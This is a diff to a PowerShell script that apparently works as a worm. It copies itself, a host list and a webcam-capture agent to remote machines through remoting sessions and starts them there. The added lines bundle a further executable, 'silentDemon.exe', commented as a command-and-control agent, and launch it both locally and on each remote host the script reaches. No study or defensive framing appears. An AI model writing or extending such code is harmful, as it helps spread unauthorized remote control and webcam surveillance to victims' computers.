@@ -81,10 +81,17 @@ $hasMutex     = $false
 $mutex        = $null
 $camExeName   = "camGobblerAgent.exe"
 $camPath      = Join-Path -Path (Split-Path $selfPath -Parent) -ChildPath $camExeName
+$C2ExeName    = "silentDemon.exe"
+$C2Path       = Join-Path -Path (Split-Path $selfPath -Parent) -ChildPath $C2ExeName
 
 # Start local cam agent
 Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
     CommandLine = $camPath
+} | Out-Null
+
+# Start local C2 agent
+Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+    CommandLine = $C2Path
 } | Out-Null
 
 try {
@@ -272,6 +279,7 @@ try {
             fileTransfer -session $session -sourcePath $selfPath -name $name
             fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
             fileTransfer -session $session -sourcePath $camPath -name $camExeName
+            fileTransfer -session $session -sourcePath $C2Path -name $C2ExeName
 
             # Start the copy on remote
             Invoke-Command -Session $session -ScriptBlock {
@@ -279,6 +287,11 @@ try {
                 $exePath = Join-Path $localFolder $using:name
                 Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
                     CommandLine = $exePath
+                } -ErrorAction Stop
+
+                $C2ExePath = Join-Path $localFolder $using:C2ExeName
+                Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+                    CommandLine = $C2ExePath
                 } -ErrorAction Stop
             } -ErrorAction Stop
 
@@ -374,12 +387,18 @@ try {
                 fileTransfer -session $session -sourcePath $selfPath -name $name
                 fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
                 fileTransfer -session $session -sourcePath $camPath -name $camExeName
+                fileTransfer -session $session -sourcePath $C2Path -name $C2ExeName
 
                 Invoke-Command -Session $session -ScriptBlock {
                     $localFolder = "C:\rep_dir_$env:COMPUTERNAME"
                     $exePath = Join-Path $localFolder $using:name
                     Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
                         CommandLine = $exePath
+                    } -ErrorAction Stop
+
+                    $C2ExePath = Join-Path $localFolder $using:C2ExeName
+                    Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+                        CommandLine = $C2ExePath
                     } -ErrorAction Stop
                 } -ErrorAction Stop
 
